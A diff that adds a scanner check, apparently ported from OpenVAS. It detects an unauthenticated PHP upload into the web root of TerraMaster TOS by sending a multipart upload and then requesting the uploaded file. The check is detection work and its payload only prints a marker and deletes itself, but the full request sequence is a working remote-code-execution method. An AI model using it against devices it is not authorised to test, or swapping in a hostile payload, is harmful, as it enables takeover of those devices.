@@ -1,0 +1,108 @@
+# TerraMaster TOS include/upload.php unauthenticated file upload into the web root (no CVE)
+#
+# /include/upload.php stores a multipart upload in the directory named by targetDir, and only
+# wants a cookie kod_name set to any value. With targetDir=/usr/www/ (the web root) an
+# unauthenticated user can place a PHP file there and run it.
+#
+# Detection (QoD 97):
+#   1. POST /include/upload.php?targetDir=/usr/www/ with the cookie kod_name=1 and a multipart
+#      file with a random name nx<hex>.php whose content is
+#        <?php echo "NOCTIS".(a*b); unlink(__FILE__); ?>
+#      (a, b random). The reply must be the plugin's JSON-RPC "result : null" answer.
+#   2. GET /nx<hex>.php must answer with NOCTIS<a*b>: the product never appears in the request,
+#      so only an executed script can print it. The script deletes itself when it runs.
+# The script removes itself when it runs. If the upload is accepted but the script is not executed
+# (PHP handed out as text), the inert file stays in the web root and nothing is reported.
+#
+# Ported from OpenVAS/Greenbone NVT 2017/gb_terramaster_file_upload_vuln.nasl
+# (OID 1.3.6.1.4.1.25623.1.0.106839, GPL-2.0-only). Difference: the uploaded script prints a computed
+# marker instead of calling phpinfo(), so a page that merely quotes the request cannot match.
+uid: 4af4458a-0dbe-4676-8dbc-8fb9d6e01c36
+name: "TerraMaster TOS include/upload.php unauthenticated file upload"
+description: |
+  The upload handler /include/upload.php of TerraMaster TOS accepts a file from an unauthenticated
+  user (any value in the kod_name cookie is enough) and stores it in the directory given by the
+  targetDir parameter, including the web root, which gives remote code execution.
+
+  This check uploads a small PHP file with a random name to /usr/www/ that prints the product of
+  two random numbers and deletes itself, then requests it and reports the vulnerability when the
+  product is returned, which only an executed script can produce.
+cves: []
+severity: critical
+category: rce
+confidence_base: 0.30
+tags: [terramaster, tos, nas, file-upload, rce, intrusive]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  # OpenVAS/Greenbone NASL 2017/gb_terramaster_file_upload_vuln.nasl (GPL-2.0-only)
+  - "https://www.terra-master.com/"
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      let a = rand_int(10000, 99999);
+      let b = rand_int(10000, 99999);
+      let n = "nx" + rand_hex(8);
+      let bound = "---------------------------" + rand_hex(12);
+      #{ file: n + ".php", bound: bound, marker: "NOCTIS" + (a * b),
+         body: "--" + bound + "\r\nContent-Disposition: form-data; name=\"file\"; filename=\"" + n + ".php\"\r\n\r\n<?php echo \"NOCTIS\".(" + a + "*" + b + "); unlink(__FILE__); ?>\r\n--" + bound + "--\r\n" }
+    store_as: q
+
+  - id: init-up
+    action: set_var
+    var_name: up
+    var_value: {status: 0, body: ""}
+
+  - id: init-run
+    action: set_var
+    var_name: run
+    var_value: {status: 0, body: ""}
+
+  - id: upload
+    action: http_request
+    method: POST
+    port: "{{port}}"
+    path: "/include/upload.php?targetDir=/usr/www/"
+    headers:
+      Cookie: "kod_name=1"
+      Content-Type: "multipart/form-data; boundary={{q.bound}}"
+    body: "{{q.body}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: up
+
+  - id: fetch
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "/{{q.file}}"
+    condition: 'up.status == 200 && type_of(up.body) == "string" && stridx(up.body, "\"result\" : null") >= 0'
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    store_as: run
+
+  - id: verdict
+    action: script
+    code: |
+      let b = if type_of(run.body) == "string" { run.body } else { "" };
+      if run.status == 200 && stridx(b, q.marker) >= 0 { "TMUPLOAD" } else { "none" }
+    store_as: v
+
+  - id: report
+    action: match
+    source: v
+    pattern: "^TMUPLOAD$"
+    on_match:
+      finding:
+        title: "TerraMaster TOS include/upload.php unauthenticated file upload"
+        description: "An unauthenticated multipart upload to /include/upload.php with targetDir=/usr/www/ stored a PHP file in the web root, and requesting it ran the script, which printed a computed marker and deleted itself. Anyone can run PHP code on the device."
+        remediation: "Update TerraMaster TOS to a release that requires authentication and restricts the upload directory, and keep the web interface off untrusted networks."
+        confidence_delta: 0.67
+        qod: 97
+        evidence: "POST /include/upload.php?targetDir=/usr/www/ stored a PHP script; GET /{{q.file}} returned the computed marker {{q.marker}}"
+      stop: true
